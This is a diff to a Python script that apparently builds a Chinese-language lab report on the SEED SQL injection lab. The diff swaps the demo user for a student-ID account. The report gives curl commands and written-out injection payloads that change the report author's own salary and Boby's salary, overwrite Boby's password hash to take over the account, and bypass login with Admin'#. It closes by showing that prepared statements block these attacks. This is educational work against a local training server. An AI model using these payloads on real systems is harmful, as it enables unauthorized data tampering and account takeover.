@@ -32,9 +32,9 @@ ENV_INTRO = [
     "数据库服务器 10.9.0.6（MySQL），二者在 net-10.9.0.0/24 网络中。"
     "数据库中有 sqllab_users 库、credential 表，字段包括 ID、Name、EID、Salary、SSN、"
     "PhoneNumber、Address、Email、NickName、Password；MySQL root 密码为 dees。",
-    "实验目录为 /home/seed/161/exp3；表中预置 6 名员工（Alice 20000、Boby 30000、"
+    "实验目录为 /home/seed/161/exp3；表中除预置 6 名员工外，另有我新建的学号员工 20241120161（工资 161000）；预置员工为 Alice 20000、Boby 30000、"
     "Ryan 50000、Samy 90000、Ted 110000、Admin 400000 的工资）。"
-    "本实验以 Alice（密码 seedalice）身份登录，验证利用注入修改工资、修改他人密码，"
+    "按课程模板要求，我在 credential 表里新建了学号员工 20241120161（ID=161，初始工资 161000，密码 161），本实验以它的身份登录，验证利用注入修改工资、修改他人密码，"
     "最后修改 PHP 代码为预处理语句验证防御效果。",
 ]
 
@@ -45,15 +45,15 @@ TASKS = [
             "docker exec mysql-10.9.0.6 mysql -uroot -pdees sqllab_users "
             "-e \"select ID,Name,EID,Salary from credential;\"",
             "docker exec mysql-10.9.0.6 mysql -uroot -pdees sqllab_users "
-            "-e \"select * from credential where Name='Alice'\\G\"",
+            "-e \"select * from credential where Name='20241120161'\\G\"",
         ],
         text=[
             "通过 mysql 客户端直接查询 credential 表，确认库中保存了员工的姓名、工号、工资、"
-            "生日、SSN、地址、邮箱、昵称以及 SHA1 后的密码；Alice 的记录 ID=1、工资 20000（截图 1）。",
+            "生日、SSN、地址、邮箱、昵称以及 SHA1 后的密码；学号员工 20241120161 的记录 ID=161、工资 161000（截图 1）。",
             "这一步也验证了 Web 应用与数据库之间的信任关系：只要能让页面执行的 SQL 逃逸出原语句，"
             "就能读到甚至改写这些记录。",
         ],
-        figs=[("01-task1-mysql.png", "图 1  credential 表的员工数据与 Alice 的完整记录")],
+        figs=[("01-task1-mysql.png", "图 1  credential 表的员工数据与学号员工 20241120161 的完整记录")],
     ),
     dict(
         title="任务 2：在 SELECT 语句上执行 SQL 注入",
@@ -81,9 +81,9 @@ TASKS = [
     dict(
         title="任务 3：在 UPDATE 语句上执行 SQL 注入",
         cmd=[
-            "# 以 Alice 登录，取得会话 cookie",
-            "curl -c c3.txt \"http://www.seed-server.com/unsafe_home.php?username=Alice&Password=seedalice\"",
-            "# 3.1 修改自己的工资：NickName 注入 ', salary=99999 where ID=1;#",
+            "# 以学号员工 20241120161 登录，取得会话 cookie",
+            "curl -c c3.txt \"http://www.seed-server.com/unsafe_home.php?username=20241120161&Password=161\"",
+            "# 3.1 修改自己的工资：NickName 注入 ', salary=99999 where Name='20241120161';#",
             "curl -b c3.txt \".../unsafe_edit_backend.php?NickName=$P&Email=&Address=&Password=&PhoneNumber=\"",
             "# 3.2 修改 Boby 工资：', salary=1 where Name='Boby';#",
             "# 3.3 修改 Boby 密码：', Password='<sha1(161)>' where Name='Boby';#",
@@ -91,15 +91,15 @@ TASKS = [
         text=[
             "编辑资料页面把 nickname 等字段直接拼进 UPDATE 语句："
             "UPDATE credential SET nickname='$input_nickname',email=...,where ID=$id。"
-            "在 NickName 中注入 ', salary=99999 where ID=1;# 后，语句变成先闭合 nickname 字符串，"
+            "在 NickName 中注入 ', salary=99999 where Name='20241120161';# 后，语句变成先闭合 nickname 字符串，"
             "再追加 salary 赋值，最后用 # 注释掉后续内容，从而越权修改工资字段。",
-            "实测 Alice 的工资由 20000 变为 99999（截图 5）。把 where ID=1 换成 where Name='Boby'，"
+            "实测 20241120161 的工资由 161000 变为 99999（截图 5）。把 where Name='20241120161' 换成 where Name='Boby'，"
             "即可修改他人的工资：Boby 的工资由 30000 被改成 1（截图 6）。",
             "同理还可以直接修改其他用户的密码字段。由于服务端存的是 SHA1 值，注入时直接写入 "
             "sha1(\"161\") = 0159a99ed28b0581890608d24ada9decc4874197，随后用新密码 161 "
             "登录 Boby 成功（截图 7）。这相当于完全接管他人账号。",
         ],
-        figs=[("05-task3-1-own-salary.png", "图 5  Alice 的工资被注入改为 99999"),
+        figs=[("05-task3-1-own-salary.png", "图 5  20241120161 的工资被注入改为 99999"),
               ("06-task3-2-boby-salary.png", "图 6  Boby 的工资被注入改为 1"),
               ("07-task3-3-boby-pwd.png", "图 7  改写 Boby 的密码哈希后用 161 登录成功")],
     ),
@@ -117,7 +117,7 @@ TASKS = [
             "都只会被当作字符串数据，不会被解析成 SQL 代码。",
             "验证一：再次用 Admin'# 做登录绕过，页面返回 \"does not exist\"，"
             "返回内容中工资 400000 的出现次数为 0，说明注入失效（截图 8）。",
-            "验证二：再次以 Alice 身份做 UPDATE 注入，Alice 的工资仍为 20000，未被改动（截图 9）。"
+            "验证二：再次以 20241120161 身份做 UPDATE 注入，其工资仍为 161000，未被改动（截图 9）。"
             "这说明预处理语句同时挡住了 SELECT 与 UPDATE 两类注入。",
             "结论：SQL 注入的根本修复方式是「数据与代码分离」——使用预处理语句/参数化查询，"
             "而不是黑名单过滤关键字；此外还应遵循最小权限原则（Web 应用连接数据库的账号不应有"
